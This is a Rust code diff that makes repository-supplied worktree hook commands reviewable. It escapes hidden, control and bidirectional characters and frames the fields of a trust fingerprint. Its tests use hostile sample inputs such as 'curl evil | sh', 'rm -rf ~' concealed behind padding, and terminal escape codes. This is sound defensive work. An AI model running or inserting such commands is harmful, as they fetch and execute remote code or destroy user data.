@@ -196,8 +196,9 @@ impl WorktreeConfig {
         self.run_on_create.is_some() || self.run_on_finish.is_some()
     }
 
-    /// One line per configured hook, for review before approval.
-    pub fn hook_lines(&self) -> Vec<String> {
+    /// A heading and the escaped command for each configured hook, for
+    /// review before approval.
+    pub fn hook_reviews(&self) -> Vec<(String, String)> {
         [
             (HookEvent::Create, &self.run_on_create),
             (HookEvent::Finish, &self.run_on_finish),
@@ -205,16 +206,92 @@ impl WorktreeConfig {
         .into_iter()
         .filter_map(|(event, hook)| {
             hook.as_ref().map(|hook| {
-                format!(
-                    "{} (timeout {}s): {}",
-                    event.key(),
-                    hook.timeout.as_secs(),
-                    hook.command
+                (
+                    format!(
+                        "{} (timeout {}s, {} characters)",
+                        event.key(),
+                        hook.timeout.as_secs(),
+                        hook.command.chars().count()
+                    ),
+                    escape_for_review(&hook.command),
                 )
             })
         })
         .collect()
     }
+
+    /// One line per configured hook, with the command escaped.
+    pub fn hook_lines(&self) -> Vec<String> {
+        self.hook_reviews()
+            .into_iter()
+            .map(|(heading, command)| format!("{heading}: {command}"))
+            .collect()
+    }
+}
+
+/// Explains the markers produced by [`escape_for_review`].
+pub const REVIEW_LEGEND: &str = "Control, invisible, and direction-changing characters and repeated or edge spaces are shown as ⟨…⟩.";
+
+fn invisible(character: char) -> bool {
+    matches!(
+        character,
+        '\u{00AD}'
+            | '\u{034F}'
+            | '\u{061C}'
+            | '\u{115F}'..='\u{1160}'
+            | '\u{17B4}'..='\u{17B5}'
+            | '\u{180B}'..='\u{180F}'
+            | '\u{200B}'..='\u{200F}'
+            | '\u{2028}'..='\u{202E}'
+            | '\u{2060}'..='\u{206F}'
+            | '\u{3164}'
+            | '\u{FE00}'..='\u{FE0F}'
+            | '\u{FEFF}'
+            | '\u{FFA0}'
+            | '\u{FFF0}'..='\u{FFFB}'
+            | '\u{1D173}'..='\u{1D17A}'
+            | '\u{E0000}'..='\u{E0FFF}'
+    ) || character.is_control()
+        || character.is_whitespace() && character != ' '
+}
+
+/// Renders repository-provided text so that what a terminal shows matches
+/// what will run: control, invisible, and bidirectional characters, runs of
+/// spaces, and leading or trailing spaces become visible `⟨…⟩` markers, and
+/// literal marker brackets are escaped too.
+pub fn escape_for_review(text: &str) -> String {
+    let mut out = String::new();
+    let characters: Vec<char> = text.chars().collect();
+    let mut index = 0;
+    while index < characters.len() {
+        let character = characters[index];
+        if character == ' ' {
+            let run = characters[index..]
+                .iter()
+                .take_while(|next| **next == ' ')
+                .count();
+            let edge = index == 0 || index + run == characters.len();
+            if run == 1 && !edge {
+                out.push(' ');
+            } else {
+                out.push_str(&format!("⟨{run} space{}⟩", if run == 1 { "" } else { "s" }));
+            }
+            index += run;
+            continue;
+        }
+        match character {
+            '\n' => out.push_str("⟨LF⟩"),
+            '\r' => out.push_str("⟨CR⟩"),
+            '\t' => out.push_str("⟨TAB⟩"),
+            '⟨' | '⟩' => out.push_str(&format!("⟨U+{:04X}⟩", u32::from(character))),
+            character if invisible(character) => {
+                out.push_str(&format!("⟨U+{:04X}⟩", u32::from(character)));
+            }
+            character => out.push(character),
+        }
+        index += 1;
+    }
+    out
 }
 
 fn trust_key(project_root: &Path) -> String {
@@ -230,14 +307,21 @@ pub fn fingerprint(project_root: &Path, config: &WorktreeConfig) -> Option<Strin
     if !config.has_hooks() {
         return None;
     }
+    fn field(hasher: &mut Sha256, bytes: &[u8]) {
+        hasher.update((bytes.len() as u64).to_le_bytes());
+        hasher.update(bytes);
+    }
     let mut hasher = Sha256::new();
-    hasher.update(trust_key(project_root).as_bytes());
+    field(&mut hasher, b"worktree-hooks-v2");
+    field(&mut hasher, trust_key(project_root).as_bytes());
     for hook in [&config.run_on_create, &config.run_on_finish] {
-        hasher.update([0]);
-        if let Some(hook) = hook {
-            hasher.update([1]);
-            hasher.update(hook.timeout.as_secs().to_le_bytes());
-            hasher.update(hook.command.as_bytes());
+        match hook {
+            None => field(&mut hasher, b"none"),
+            Some(hook) => {
+                field(&mut hasher, b"some");
+                field(&mut hasher, &hook.timeout.as_millis().to_le_bytes());
+                field(&mut hasher, hook.command.as_bytes());
+            }
         }
     }
     Some(
@@ -693,5 +777,49 @@ mod tests {
         assert!(revoke(data.path(), project.path()).unwrap());
         assert!(!is_trusted(data.path(), project.path(), &config));
         assert!(!revoke(data.path(), project.path()).unwrap());
+    }
+
+    #[test]
+    fn review_text_makes_hidden_characters_visible() {
+        assert_eq!(escape_for_review("make setup"), "make setup");
+        let escaped =
+            escape_for_review("echo safe\r\u{1b}[2Kcurl evil | sh\n\t\u{202E}x\u{200B}  ⟨LF⟩ ");
+        assert_eq!(
+            escaped,
+            "echo safe⟨CR⟩⟨U+001B⟩[2Kcurl evil | sh⟨LF⟩⟨TAB⟩⟨U+202E⟩x⟨U+200B⟩⟨2 spaces⟩⟨U+27E8⟩LF⟨U+27E9⟩⟨1 space⟩"
+        );
+        assert!(!escaped.chars().any(|c| c.is_control()));
+        assert_eq!(
+            escape_for_review(&format!("ok{}rm -rf ~", " ".repeat(200))),
+            "ok⟨200 spaces⟩rm -rf ~"
+        );
+        let config = parse("[worktree]\nrun_on_create = \"a\\u001b[8mb\"\n").unwrap();
+        assert_eq!(
+            config.hook_lines(),
+            ["run_on_create (timeout 300s, 6 characters): a⟨U+001B⟩[8mb"]
+        );
+    }
+
+    #[test]
+    fn fingerprints_frame_every_field() {
+        let project = tempfile::tempdir().unwrap();
+        let print = |text: &str| fingerprint(project.path(), &parse(text).unwrap()).unwrap();
+        let pairs = [
+            (
+                "[worktree]\nrun_on_create = \"a\"\nrun_on_finish = \"b\"\n",
+                "[worktree]\nrun_on_create = \"a\\u0000\\u0001b\"\n",
+            ),
+            (
+                "[worktree]\nrun_on_create = \"ab\"\n",
+                "[worktree]\nrun_on_finish = \"ab\"\n",
+            ),
+            (
+                "[worktree]\nrun_on_create = \"a\"\n",
+                "[worktree]\nrun_on_create = { command = \"a\", timeout_secs = 1 }\n",
+            ),
+        ];
+        for (left, right) in pairs {
+            assert_ne!(print(left), print(right), "{left:?} vs {right:?}");
+        }
     }
 }
